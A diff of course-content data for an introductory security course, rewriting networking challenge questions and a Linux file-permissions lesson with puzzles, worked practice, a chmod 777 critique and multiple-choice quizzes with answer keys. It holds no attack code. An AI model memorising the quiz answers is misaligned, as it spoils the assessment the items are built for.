-        { q: "The edge router's table routes 10.0.7.0/24 via 10.0.4.9 and has a default via 172.16.8.254. A packet for 10.0.7.20 arrives. Which rule applies and why?", o: ["The default — defaults are evaluated before static routes in Linux", "The static /24 — longest prefix match beats the shorter /0 regardless of order", "The connected 10.0.4.0/24 — the packet's source interface decides first", "Neither — the router forwards to 10.0.4.9 only if the default gateway is down"], a: 1, why: "Linux routing is longest-prefix-match: /24 matches 24 bits of the destination, /0 matches none, so the static route wins.", d: {"0":"Tempting because 'default' suggests first resort — but Linux routing evaluates all matching prefixes and keeps the longest; the /0 matches zero bits of the destination and loses on length alone.","2":"This is longest-prefix match: the /24 matches 24 bits of 10.0.7.20, the /0 matches none, so the static route wins regardless of order or metric.","3":"Tempting because the packet's journey started on eth0 — but routing is destination-based and decided before the source interface is finalized. Follow the destination bits."} },
-        { q: "dig shows app.example.com as a CNAME to edge.example.net with a 60-second A record, and legacy.example.com as a CNAME to app.example.com with an 86400-second TTL. Why does the legacy chain matter during a migration?", o: ["It does not — CNAME chains are re-resolved on every new connection", "Resolvers may serve the cached legacy alias for up to a day, pointing stragglers at the old path", "The MX record overrides CNAME chains for all mail traffic during the move", "The 60-second A record forces the 86400 CNAME to expire at the same time"], a: 1, why: "Each record caches under its own TTL; the 86400 CNAME keeps resolvers on the old chain long after the A record has changed.", d: {"0":"Tempting because 'names resolve fresh each time' is the mental model — but resolvers cache every hop under its own TTL; fresh resolution still returns a cached alias for up to a day.","2":"This is the per-record TTL accounting: the 86400 CNAME keeps resolvers serving the old path long after the 60-second A record has changed — stragglers by design.","3":"Tempting because MX records feel authoritative — but mail routing and CNAME chains answer different questions; the MX never overrides web resolution for browsers."} },
-        { q: "ss -tulpn shows python3 -m http.server on 0.0.0.0:5985 and nginx on 10.0.4.11:80/443. What is the security difference between the two bindings?", o: ["None — 0.0.0.0 and a single address are equivalent for listeners", "The python server accepts connections on every interface, while nginx answers only on the LAN address", "nginx's binding is invalid because listeners require 0.0.0.0", "The python server only accepts localhost traffic despite the 0.0.0.0 display"], a: 1, why: "A 0.0.0.0 bind listens on all interfaces including any external-facing one; pinning to 10.0.4.11 limits the listener to that address.", d: {"0":"Tempting because both lines end in a port — but 0.0.0.0 and a specific address are different binds with different reach; the whole point of the address field is which interfaces hear the listener.","2":"This is the binding difference: 0.0.0.0 listens on every interface including any external-facing one, while the pinned 10.0.4.11 address answers only on the LAN side.","3":"Tempting because '0.0.0.0' looks like a special server address — but the reverse is true: listeners may bind a single address, and nginx does exactly that in the artifact."} },
-        { q: "A resolver answers example.com with 'MX 10 mail.example.com', but mail.example.com has no A or AAAA record. What is the practical result?", o: ["Mail falls back to the apex A record for example.com", "Senders cannot establish where to deliver — an MX that does not resolve breaks mail delivery", "The MX is ignored and the CNAME chain is used instead", "Mail is queued until the TTL on the MX record expires"], a: 1, why: "MX only names the host; the sender must then resolve that name to an address, and with no address record delivery fails.", d: {"0":"Tempting because falling back to the apex feels like DNS's forgiving nature — but senders follow the MX literally; nothing in resolution substitutes a different name when the MX's host lacks an address.","2":"This is the two-step resolution the lesson teaches: MX names a host, then the sender must resolve THAT name — with no address record, delivery has nowhere to go.","3":"Tempting because CNAME chains do get followed — but mail delivery follows MX, not CNAMEs; the alias chain for web traffic never substitutes for a missing mail-host address."} },
-      ],
+      "challenge": [
+        {
+          "q": "A packet capture on the web server shows client SYN packets arriving, no SYN-ACK replies leaving, and empty HTTP logs. Which layer do you troubleshoot first?",
+          "o": [
+            "Layer 7: the web app must be crashing on every request",
+            "Layer 4: the TCP handshake is failing before the web app ever sees a request",
+            "Layer 2: the client is using the wrong MAC address",
+            "Layer 6: TLS encryption is failing"
+          ],
+          "a": 1,
+          "why": "If SYN arrives and no SYN-ACK leaves, the Layer 4 TCP handshake never completes, so Layer 7 HTTP never even runs.",
+          "d": {
+            "0": "The app cannot crash on a request it never received; the connection stopped at Layer 4.",
+            "2": "If Layer 2 MAC delivery failed, the client's SYN packets would never reach the server.",
+            "3": "TLS only starts after the TCP 3-way handshake finishes."
+          }
+        },
+        {
+          "q": "A router has '10.0.7.0/24 via 10.0.4.9' and 'default via 172.16.8.254'. A packet for 10.0.7.20 arrives. Which route wins and why?",
+          "o": [
+            "The default route, because defaults are checked first",
+            "10.0.7.0/24, because longest-prefix match (/24) always beats /0",
+            "10.0.4.0/24, because the packet came from that subnet",
+            "10.0.7.0/24 only runs if the default gateway goes offline"
+          ],
+          "a": 1,
+          "why": "Routers always pick the most specific matching destination prefix: /24 beats the 0.0.0.0/0 default route.",
+          "d": {
+            "0": "Default routes (0.0.0.0/0) are always the last resort when no more specific prefix matches.",
+            "2": "Standard routing matches the destination IP (10.0.7.20), not the source interface.",
+            "3": "Specific static routes take priority over the default route even when the default gateway is healthy."
+          }
+        },
+        {
+          "q": "app.example.com has a 60-second A record, and legacy.example.com is a CNAME pointing to app.example.com with an 86400-second (24-hour) TTL. Why does that matter during a migration?",
+          "o": [
+            "It does not matter because CNAMEs are never cached",
+            "Resolvers can cache legacy.example.com for up to 24 hours, keeping some users on the old path",
+            "The MX record overrides CNAME TTLs during a migration",
+            "The 60-second A record forces the 24-hour CNAME cache to expire early"
+          ],
+          "a": 1,
+          "why": "Every DNS record caches for its own TTL. A 24-hour CNAME TTL stays cached long after a 60-second A record updates.",
+          "d": {
+            "0": "DNS resolvers cache CNAME records just like A records.",
+            "2": "MX records only handle email routing and do not override web CNAME TTLs.",
+            "3": "A shorter TTL on one record does not force resolvers to drop a separate record with a longer TTL."
+          }
+        },
+        {
+          "q": "ss -tulpn shows python3 listening on 0.0.0.0:5985 and nginx listening on 10.0.4.11:80/443. What is the security difference?",
+          "o": [
+            "None: 0.0.0.0 and a specific IP behave the same way",
+            "python3 accepts connections on every interface (including external ones), while nginx only listens on the LAN IP",
+            "nginx's config is broken because services must bind to 0.0.0.0",
+            "0.0.0.0 means localhost-only access"
+          ],
+          "a": 1,
+          "why": "Binding to 0.0.0.0 exposes a listener on every network interface on the host; binding to 10.0.4.11 restricts it to that single interface.",
+          "d": {
+            "0": "0.0.0.0 listens on all interfaces, whereas a specific IP listens on just one.",
+            "2": "Binding to a specific internal IP is a standard hardening practice, not an error.",
+            "3": "127.0.0.1 is localhost-only; 0.0.0.0 is the opposite (all interfaces)."
+          }
+        },
+        {
+          "q": "DNS returns 'MX 10 mail.example.com' for example.com, but mail.example.com has no A or AAAA record. What happens to incoming email?",
+          "o": [
+            "Email automatically delivers to example.com's web server instead",
+            "Email delivery fails because sending servers cannot resolve mail.example.com to an IP address",
+            "Email uses the CNAME record for app.example.com instead",
+            "Email waits for the MX TTL to expire and then delivers"
+          ],
+          "a": 1,
+          "why": "An MX record only gives a hostname. Senders must resolve that hostname to an IP address (A/AAAA) to deliver mail.",
+          "d": {
+            "0": "Once an MX record exists, mail servers try to resolve that MX target rather than silently falling back.",
+            "2": "Mail servers do not guess unrelated web subdomains like app.example.com.",
+            "3": "Waiting for TTL expiry does not create a missing A/AAAA record."
+          }
+        }
+      ]
     },
     {
-      id: "linux",
-      title: "Linux & OS Security Basics",
-      code: "LIN",
-      skill: "Decode ls -l and sudo -l output to state exactly who may read, write, or execute a file and run which command as root",
-      blurb: "Permissions, privilege, processes, and the log trails they leave behind.",
-      tags: "permissions chmod rwx setuid sudo passwd users processes ps systemctl cron persistence logs journalctl auth.log evidence",
-      subs: [
+      "id": "linux",
+      "title": "Linux & OS Security Basics",
+      "code": "LIN",
+      "skill": "Decode ls -l and sudo -l output to state exactly who may read, write, or execute a file and run which command as root",
+      "blurb": "Permissions, privilege, processes, and the log trails they leave behind.",
+      "tags": "permissions chmod rwx setuid sudo passwd users processes ps systemctl cron persistence logs journalctl auth.log evidence",
+      "subs": [
         {
-          id: "perms", title: "Filesystem & permissions", mins: 12,
-          puzzle: {"q":"A teammate ran chmod 644 /srv/deploy/README and the contractor STILL could not read it. The listing:\ndrwxr-x---  4 deploy webteam  4096  /srv/deploy\n-rw-r--r--  1 deploy webteam   220  /srv/deploy/README\nThe file's other-triple says r. What bit is actually in the way?","hint":"The kernel checks every directory component along the path before it ever reaches the file's own bits. Which bit does the directory withhold from 'others'?","answer":"The directory's other-triple is --- — no execute — and without x on the directory, outsiders cannot traverse into anything inside it, world-readable file or not. Permission checks stack along the path. This lesson is about the triples AND the path they live on."},
-          analogy: {"model":"Permissions are a hotel key-card system: your own room key (owner bits), a floor key for staff (group bits), and the lobby doors (other bits). Each card reader checks exactly one key.","breaks":"Hotel doors are independent — a working lobby key cannot be voided by a broken corridor reader. In Unix the checks STACK: every directory from / down must grant x, so one broken hinge anywhere on the path blocks the door regardless of the file's own card. And first-match has no hotel equivalent: if you are the owner, only your key is ever checked — the staff key is never consulted."},
-          practice: {"worked":"Decode the artifact's app.conf line: '-rw-r-----  deploy webteam'. Narrate the kernel's walk for a webteam member named mia (not the owner): (1) Is mia's uid == deploy? No — the owner triple is skipped entirely; first match wins. (2) Is mia's gid in webteam? Yes — the GROUP triple applies: r--. (3) Verdict: mia may read, may not write, no matter what the other triple says. The trap this avoids: assuming the most permissive triple wins — the kernel never shops around among triples.","step2":"Now the harder line: deploy-helper is '-rwsr-xr-x root root'. The owner triple is settled (setuid root). Complete only the final step: what is the EFFECTIVE identity of deploy-helper when launched by the contractor, and what does that imply about which files the process can open?","step2sol":"Effective uid 0 — setuid substitutes the file owner's identity for the executor's. The process can open anything root can, which is why setuid binaries get audited: the bits lent to the contractor are root's, not the contractor's.","step3":"Half-done: the contractor (no shared group) should read README, and you have decided to fix the DIRECTORY. Finish it: give the exact chmod that grants traverse-only for others (no listing), show the digit reasoning, and give the check that confirms the fix without granting more than intended.","step3sol":"chmod o+x /srv/deploy — add 1 (execute) to the others triple: --- becomes --x, traverse without list. Confirm with stat -c '%A' /srv/deploy (others triple must be exactly --x, not r-x) and a sudo -u contractor test -r /srv/deploy/README && echo ok.","blank":"You are given a fresh directory: drwxrwx--- app teamA, containing secrets.env (-rw-rw---- app teamA) and a setgid subdirectory. A new contractor must run one script that READS secrets.env but must never change it, without being added to teamA. Write the plan: the exact permission changes, the reasoning per triple, and the residual risk you accept."},
-          critique: {"brief":"A teammate 'fixed' a shared-team directory with the change below. It works today and corrupts ownership silently next week.","code":"# make /srv/shared usable by the whole webteam\n$ chmod -R 777 /srv/shared\n$ ls -ld /srv/shared\ndrwxrwxrwx  12 webteam webteam  4096  /srv/shared","fix":"The flaw: 777 grants write and execute to every account on the host — any user, or any compromised process, can now add, replace, or delete team files; it is a finding, not a fix. The assumption that broke it: 'permissions are fiddly, grant everything and move on' — when the group triple was the actual tool. Fix: chgrp webteam the directory, chmod 2775 it (setgid so new files inherit the group), and manage membership instead of opening the door to the world."},
-          intro: `<p>Every file carries three permission triples — owner, group, others — with read (<code>r</code>=4), write (<code>w</code>=2), execute (<code>x</code>=1). On directories, <code>x</code> means 'may enter and traverse', so a missing execute bit hides everything inside regardless of file bits. The setuid bit adds a fourth dimension: run with the owner's identity.</p>`,
-          explain: `<div class="explain"><h4>What the bits mean</h4><p>Every file carries three permission triples — owner, group, others — each with read, write, and execute. The shorthand is octal: r=4, w=2, x=1, so rw-r----- is 640. The kernel evaluates exactly one triple per access, and first match wins: if your uid owns the file, the owner bits apply and group membership is never consulted; otherwise a matching gid takes the group bits; otherwise the other bits govern. It is a first-match design, not a most-permissive one.</p><h4>Directories are different</h4><p>On a directory, r permits listing entry names, w permits creating and deleting entries, and x permits entering and traversing — reaching anything inside. A directory of drwxr-x--- whose files are world-readable still blocks outsiders: without x on the directory they cannot traverse the path at all, and permission checks stack along every component of the path. That is why the classic support question — the file says r for others, why can they not read it — is almost always a missing x on a parent directory.</p><h4>Special bits</h4><ul><li>setuid (s in the owner execute slot, as in rwsr-xr-x): the process runs with the file owner's effective uid. Root-owned setuid binaries are privilege gates and belong on every audit checklist.</li><li>setgid on a directory: new files inherit the directory's group — the standard fix for shared team directories.</li><li>Sticky bit (t in the others execute slot, as in /tmp's drwxrwxrwt): only the file's owner may delete it, even inside a world-writable directory.</li></ul><h4>Pitfalls and exam traps</h4><ul><li>chmod 777 is not a fix, it is a finding; setuid on a shell script is ignored by most modern kernels.</li><li>umask subtracts from the default 666/777 at creation time: umask 022 yields 644 files and 755 directories.</li><li>Ownership check comes first: a group member who also owns the file gets owner bits, even if they are weaker.</li></ul></div>`,
-          simple: { title: "First matching triple wins", svg: `<svg viewBox="0 0 720 140" xmlns="http://www.w3.org/2000/svg"><rect x="40" y="40" width="190" height="60" fill="none" stroke="hsl(142 76% 36%)"/><text x="135" y="76" text-anchor="middle" fill="hsl(142 76% 36%)" font-family="monospace" font-size="14">OWNER FIRST</text><rect x="265" y="40" width="190" height="60" fill="none" stroke="hsl(217 32% 30%)"/><text x="360" y="76" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="14">GROUP</text><rect x="490" y="40" width="190" height="60" fill="none" stroke="hsl(217 32% 30%)"/><text x="585" y="76" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="14">OTHERS</text></svg>` },
-          artifact: {
-            caption: "ls -l /srv/deploy — one directory, three owners",
-            type: "terminal",
-            body: `$ ls -l /srv/deploy\ntotal 24\ndrwxr-x---  4 deploy webteam  4096 May 12 09:02 .\n-rw-r-----  1 deploy webteam  1832 May 12 09:02 app.conf\n-rwsr-xr-x  1 root   root    14256 May 11 17:40 <span class="hl">deploy-helper</span>\n-rw-r--r--  1 deploy webteam   220 May 10 08:15 README\n$ stat -c '%A %U:%G %n' /srv/deploy/app.conf\n-rw-r----- deploy:webteam /srv/deploy/app.conf`,
-            notes: `<p><span class="an">Read</span><strong>app.conf</strong> is rw for deploy, read-only for webteam, invisible to others — and the parent directory's <code>drwxr-x---</code> means outsiders cannot even list the directory. <strong>deploy-helper</strong> is setuid root (<code>rws</code>): anyone who executes it runs with root's effective uid, which is why setuid binaries get audited.</p>`,
+          "id": "perms",
+          "title": "Filesystem & permissions",
+          "mins": 12,
+          "puzzle": {
+            "q": "A teammate ran chmod 644 /srv/deploy/README so a contractor could read it, yet the contractor still got 'Permission denied'. Look at the folder line:\ndrwxr-x---  4 deploy webteam  4096 May 12 09:02 /srv/deploy\nWhy is the contractor still blocked?",
+            "hint": "Check the last three characters (the 'others' bits) on the /srv/deploy folder itself.",
+            "answer": "The folder /srv/deploy has '---' for others (no read and no execute). Because the contractor is not in the webteam group, Linux blocks them from even entering the folder before it ever checks README's permissions."
           },
-          diagram: {
-            title: "How the kernel picks a permission triple",
-            svg: `<svg viewBox="0 0 720 200" role="img" xmlns="http://www.w3.org/2000/svg"><rect x="270" y="15" width="180" height="36" fill="none" stroke="hsl(217 32% 30%)"/><text x="360" y="38" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">open(app.conf) uid=1042 gid=webteam</text><line x1="360" y1="51" x2="360" y2="70" stroke="hsl(217 32% 30%)"/><rect x="60" y="70" width="180" height="46" fill="none" stroke="hsl(217 32% 30%)"/><text x="150" y="90" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">uid == owner?</text><text x="150" y="106" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">use owner bits rw-</text><rect x="270" y="70" width="180" height="46" fill="none" stroke="hsl(142 76% 36%)"/><text x="360" y="90" text-anchor="middle" fill="hsl(142 76% 36%)" font-family="monospace" font-size="11">gid in group?</text><text x="360" y="106" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">use group bits r--</text><rect x="480" y="70" width="180" height="46" fill="none" stroke="hsl(217 32% 30%)"/><text x="570" y="90" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">otherwise</text><text x="570" y="106" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">use other bits ---</text><line x1="360" y1="70" x2="160" y2="70" stroke="hsl(217 32% 30%)"/><line x1="360" y1="70" x2="360" y2="70" stroke="hsl(217 32% 30%)"/><line x1="360" y1="70" x2="560" y2="70" stroke="hsl(217 32% 30%)"/><text x="360" y="160" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">-rw-r----- deploy:webteam → uid 1042 + gid webteam → read only</text></svg>`,
+          "analogy": {
+            "model": "Think of Linux permissions like a hotel: owner bits are your private room key, group bits are the staff master key for that floor, and other bits are what any visitor in the lobby can do.",
+            "breaks": "Special bits like setuid (s) act like a staff badge that temporarily gives any guest master-key powers while running one specific program. A bug in a root-owned setuid binary hands over the whole server."
           },
-          recall: `r=4 w=2 x=1; triples are owner, group, others. Directory x = may enter. Setuid (rws) = run as the file's owner, usually root.`,
-          quiz: [
-            { q: "A member of webteam who is not the deploy user needs to edit app.conf. Per the artifact's bits, what can they do today?", o: ["Nothing at all — webteam members cannot even open the file", "Read it but not write — the group triple grants r only", "Full edit — group read permission always implies write on config files", "Edit only through the parent directory's execute bit, which copies it"], a: 1, why: "-rw-r----- gives the group read alone; writing requires the w bit or a membership change to a group that holds it.", d: {"0":"Tempting because the directory looks hostile — but this question is scoped to webteam members, who pass the directory's group check, and the file grants the group read. Trace the walk for a group member before declaring total denial.","2":"This is first-match done right: the member is not the owner, IS in webteam, so the group triple r-- governs — read without write.","3":"Tempting because 'can access' feels like one property — but read and write are independent digits (4 vs 2) on every triple; no read permission ever implies write."} },
-            { q: "Why does deploy-helper being rwsr-xr-x and owned by root deserve a second look during a review?", o: ["Root-owned files always run as root, so the s adds nothing to review", "The setuid bit means every local user who executes it runs it with root's effective uid", "The x for others means everyone on the system can rewrite the binary", "rws marks it as a shell script, and scripts cannot be audited like binaries"], a: 1, why: "Setuid elevates execution to the owner — root here — for any caller; that privilege transfer is exactly what reviewers trace.", d: {"0":"Tempting because root-owned files do run as root — when ROOT runs them. The s is what extends that privilege to every caller; the question is what changes for a non-root user.","2":"This names the mechanism: setuid makes every local user who executes the binary run it with root's effective uid — exactly the privilege transfer reviewers trace.","3":"Tempting because x-for-others looks generous — but x permits executing the binary, while rewriting it needs w, which others lack. Running a program and modifying it are different bits."} },
-            { q: "A contractor account shares no group with /srv/deploy and only needs to read README. Which triple does the kernel's check land on?", o: ["Owner bits — contractor accounts are always evaluated as the first triple", "Other bits r-- — an unknown uid with no matching gid falls through to others", "Group bits — the kernel tries group membership first for non-owners", "Access denied — others can never read files inside /srv/deploy"], a: 1, why: "The check runs owner, then group, then others; with no uid or gid match, the other triple governs — and README is world-readable.", d: {"0":"Tempting because owner checks come first — but the contractor is not deploy, so the uid test FAILS and the walk moves on. Trace the three questions in order to find where a non-owner, non-member lands.","2":"Tempting because group checks feel privileged — but the walk tries group only after the owner test fails; it never reorders. The contractor shares no gid with webteam, so the group triple is skipped too.","3":"This is where the walk lands: no uid match, no gid match — the other triple governs, and README's other triple grants r. (The directory traversal question is separate — see this module's challenge.)"} },
-            {"q":"The app.conf file (-rw-r--r--) sits on a host addressed 10.0.4.11/24. A reviewer claims: 'world-readable is fine here — the host is on a private subnet.' Reusing the subnetting lesson's private-range facts, evaluate the claim.","o":["Correct — RFC1918 addresses are unreachable from the internet, so the file bits are irrelevant","Mostly right — private addressing prevents all external access, so only local users matter","Wrong assumption — 10/8 being non-routable on the public internet is a routing fact; any VPN client, dual-homed host, or NAT rule that can reach 10.0.4.0/24 can still read the file, so the bits remain the actual access control","Irrelevant — file permissions apply only to local logins, so the network question never arises"],"a":2,"why":"RFC1918 keeps 10/8 off the public routing table — a routing property, not a permission system. Access still flows from anything that can route into the subnet: a VPN client, another compromised internal host, a NAT or port-forward rule. Private address space reduces exposure; the file's own bits remain the gate that decides who may read.","d":{"0":"Tempting because 'unreachable from the internet' is TRUE — but it says nothing about the dozens of hosts sharing the /24. Ask who else counts as 'local' on a private subnet before calling the bits irrelevant.","1":"Tempting because 'only local users' narrows the problem nicely — but it quietly assumes the subnet boundary is a security boundary. One dual-homed or compromised host inside 10/8 reroutes that assumption in a single hop.","3":"Tempting because permissions and networking do feel like separate worlds — but they are two layers of one exposure question: the network decides who can CONNECT, the bits decide what they may READ. Dropping either half misses half the finding."}},
-          ],
+          "practice": {
+            "worked": "Look at app.conf in the artifact: '-rw-r----- 1 deploy webteam'. Step 1: Owner (deploy) has rw- (read and write). Step 2: Group (webteam) has r-- (read only). Step 3: Others have --- (no access). Result: a webteam member can read app.conf, but cannot edit it.",
+            "step2": "Look at deploy-helper: '-rwsr-xr-x 1 root root'. Why should a security reviewer inspect this file carefully?",
+            "step2sol": "The 's' in rws means setuid is enabled and the file is owned by root. Any local user who executes deploy-helper runs it with root privileges, making it a prime privilege-escalation target.",
+            "step3": "A contractor is not the owner and not in webteam, and only needs to read README. Which permission group applies to them, and what minimum bits do they need on README?",
+            "step3sol": "The 'others' group applies to them. They need r-- (read only, 4) on README, plus --x (execute/traverse) on the parent folder so they can reach it.",
+            "blank": "In two or three short sentences, explain what 'chmod 640 app.conf' sets for owner, group, and others, and why it is much safer than 'chmod 777 app.conf'."
+          },
+          "critique": {
+            "brief": "Someone tried to make /srv/shared usable by the webteam group with one command. Spot the security mistake.",
+            "code": "# make /srv/shared usable by the whole webteam\n$ chmod -R 777 /srv/shared\n$ ls -ld /srv/shared\ndrwxrwxrwx  12 deploy webteam 4096 May 12 09:10 /srv/shared",
+            "fix": "chmod -R 777 gives read, write, and execute permissions to EVERY user on the server, not just webteam. Any compromised service account can now tamper with shared code or drop malicious binaries. Fix: set group ownership to webteam and use chmod 770 on folders and 660 on files."
+          },
+          "intro": "<p>Every file and folder in Linux has three permission groups: <strong>owner</strong>, <strong>group</strong>, and <strong>others</strong>. Each group gets <code>r</code> (read), <code>w</code> (write), and <code>x</code> (execute). On a folder, <code>x</code> means you can enter it; without <code>x</code> on the parent folder, even a readable file inside stays blocked.</p>",
+          "explain": "<div class=\"explain\"><h4>Reading ls -l permissions</h4><p>A permission string like <code>-rw-r-----</code> has 10 characters: the first is the type (<code>-</code> for file, <code>d</code> for directory), followed by three 3-letter groups for <strong>owner</strong>, <strong>group</strong>, and <strong>others</strong>.</p><ul><li><code>r</code> (4) = read file contents (or list folder names).</li><li><code>w</code> (2) = edit file (or add/delete files inside a folder).</li><li><code>x</code> (1) = run a program/script (or enter a folder to reach files inside).</li></ul><p>Numbers like <code>640</code> just add those values up per group: owner <code>rw-</code> (4+2=6), group <code>r--</code> (4), others <code>---</code> (0).</p><h4>Special bits to watch closely</h4><p>If you see an <code>s</code> in the owner execute spot (like <code>-rwsr-xr-x</code> owned by <code>root</code>), that is the <strong>setuid</strong> bit. Anyone who runs that program temporarily runs with the file owner's privileges (root). Attackers hunt for misconfigured setuid binaries to escalate privileges.</p><h4>Common traps</h4><ul><li>Never run <code>chmod -R 777</code> to fix a permission error. It makes every file world-writable and executable by any local user.</li><li>Being on a private IP (like <code>10.0.4.11</code>) does not make a world-readable config file safe; any compromised local account or web app on that server can still read it.</li></ul></div>",
+          "simple": {
+            "title": "First matching triple wins",
+            "svg": "<svg viewBox=\"0 0 720 140\" xmlns=\"http://www.w3.org/2000/svg\"><rect x=\"40\" y=\"40\" width=\"190\" height=\"60\" fill=\"none\" stroke=\"hsl(142 76% 36%)\"/><text x=\"135\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(142 76% 36%)\" font-family=\"monospace\" font-size=\"14\">OWNER FIRST</text><rect x=\"265\" y=\"40\" width=\"190\" height=\"60\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"360\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"14\">GROUP</text><rect x=\"490\" y=\"40\" width=\"190\" height=\"60\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"585\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"14\">OTHERS</text></svg>"
+          },
+          "artifact": {
+            "caption": "ls -l /srv/deploy: one directory, three owners",
+            "type": "terminal",
+            "body": "$ ls -l /srv/deploy\ntotal 24\ndrwxr-x---  4 deploy webteam  4096 May 12 09:02 .\n-rw-r-----  1 deploy webteam  1832 May 12 09:02 app.conf\n-rwsr-xr-x  1 root   root    14256 May 11 17:40 <span class=\"hl\">deploy-helper</span>\n-rw-r--r--  1 deploy webteam   220 May 10 08:15 README\n$ stat -c '%A %U:%G %n' /srv/deploy/app.conf\n-rw-r----- deploy:webteam /srv/deploy/app.conf",
+            "notes": "<p><span class=\"an\">Read</span><strong>app.conf</strong> is rw for deploy, read-only for webteam, invisible to others: and the parent directory's <code>drwxr-x---</code> means outsiders cannot even list the directory. <strong>deploy-helper</strong> is setuid root (<code>rws</code>): anyone who executes it runs with root's effective uid, which is why setuid binaries get audited.</p>"
+          },
+          "diagram": {
+            "title": "How the kernel picks a permission triple",
+            "svg": "<svg viewBox=\"0 0 720 200\" role=\"img\" xmlns=\"http://www.w3.org/2000/svg\"><rect x=\"270\" y=\"15\" width=\"180\" height=\"36\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"360\" y=\"38\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"12\">open(app.conf) uid=1042 gid=webteam</text><line x1=\"360\" y1=\"51\" x2=\"360\" y2=\"70\" stroke=\"hsl(217 32% 30%)\"/><rect x=\"60\" y=\"70\" width=\"180\" height=\"46\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"150\" y=\"90\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">uid == owner?</text><text x=\"150\" y=\"106\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">use owner bits rw-</text><rect x=\"270\" y=\"70\" width=\"180\" height=\"46\" fill=\"none\" stroke=\"hsl(142 76% 36%)\"/><text x=\"360\" y=\"90\" text-anchor=\"middle\" fill=\"hsl(142 76% 36%)\" font-family=\"monospace\" font-size=\"11\">gid in group?</text><text x=\"360\" y=\"106\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">use group bits r--</text><rect x=\"480\" y=\"70\" width=\"180\" height=\"46\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"570\" y=\"90\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">otherwise</text><text x=\"570\" y=\"106\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">use other bits ---</text><line x1=\"360\" y1=\"70\" x2=\"160\" y2=\"70\" stroke=\"hsl(217 32% 30%)\"/><line x1=\"360\" y1=\"70\" x2=\"360\" y2=\"70\" stroke=\"hsl(217 32% 30%)\"/><line x1=\"360\" y1=\"70\" x2=\"560\" y2=\"70\" stroke=\"hsl(217 32% 30%)\"/><text x=\"360\" y=\"160\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">-rw-r----- deploy:webteam → uid 1042 + gid webteam → read only</text></svg>"
+          },
+          "recall": "Permissions = owner, group, others (r=4, w=2, x=1). Folders need x to enter. Root setuid (rws) runs as root. Never use chmod 777.",
+          "quiz": [
+            {
+              "q": "A member of webteam (who is not the deploy user) tries to edit app.conf (-rw-r----- deploy webteam). What can they do?",
+              "o": [
+                "Read and write app.conf because they are in the group",
+                "Read app.conf, but not write to it, because the group bits are r-- only",
+                "Neither read nor write because only deploy has access",
+                "Execute app.conf as root"
+              ],
+              "a": 1,
+              "why": "The middle three bits (r--) control group access, so webteam members can read app.conf but cannot modify it.",
+              "d": {
+                "0": "The group bits are r--, with no w (write) bit set.",
+                "2": "Members of the owning group (webteam) do have read access.",
+                "3": "There is no execute or setuid bit on app.conf, and it is owned by deploy, not root."
+              }
+            },
+            {
+              "q": "Why does deploy-helper (-rwsr-xr-x, owned by root) deserve a closer security review?",
+              "o": [
+                "The 's' means the file is encrypted and cannot be scanned",
+                "The setuid bit means any local user who runs it executes with root privileges",
+                "It is missing read permission for root",
+                "It can only run over SSH"
+              ],
+              "a": 1,
+              "why": "A root-owned setuid binary runs with root's effective UID no matter who launches it, so any bug inside can grant full root access.",
+              "d": {
+                "0": "The 's' stands for setuid (set user ID), not encryption.",
+                "2": "The first group is rws, which includes read, write, and execute plus setuid for root.",
+                "3": "File permission bits apply locally and have nothing to do with SSH."
+              }
+            },
+            {
+              "q": "A contractor account is not the owner and is not in webteam. They only need to read README. Which permission group controls their access to README?",
+              "o": [
+                "Owner bits (rw-)",
+                "Other bits (r--), because neither owner nor group matches",
+                "Group bits (r--)",
+                "Root bits (rwx)"
+              ],
+              "a": 1,
+              "why": "When a user is neither the file owner nor a member of the file's group, Linux falls through to the 'others' permission bits.",
+              "d": {
+                "0": "Owner bits only apply to the single user who owns the file.",
+                "2": "Group bits only apply if the user belongs to the file's assigned group.",
+                "3": "There is no separate 'root bits' triple in Unix permissions."
+              }
+            },
+            {
+              "q": "app.conf is world-readable (-rw-r--r--) on a host at private IP 10.0.4.11/24. A reviewer says, 'World-readable is fine because 10.x is not on the internet.' What is wrong with that claim?",
+              "o": [
+                "10.0.4.11 is actually a public IP address",
+                "Linux permissions stop network packets, not local users",
+                "A private IP only blocks direct public routing; any local user or compromised service on the host can still read the file",
+                "World-readable files automatically get uploaded to DNS"
+              ],
+              "a": 2,
+              "why": "Network routing and local filesystem permissions protect different boundaries. Any low-privilege account on 10.0.4.11 can still read a 644 config file.",
+              "d": {
+                "0": "10.0.0.0/8 is an RFC 1918 private address range.",
+                "1": "Linux file permissions control local accounts and processes, not network packets.",
+                "3": "File permissions never publish files to DNS."
+              }
+            }
+          ]
         },
         {
-          id: "users", title: "Users, sudo & privilege", mins: 12,
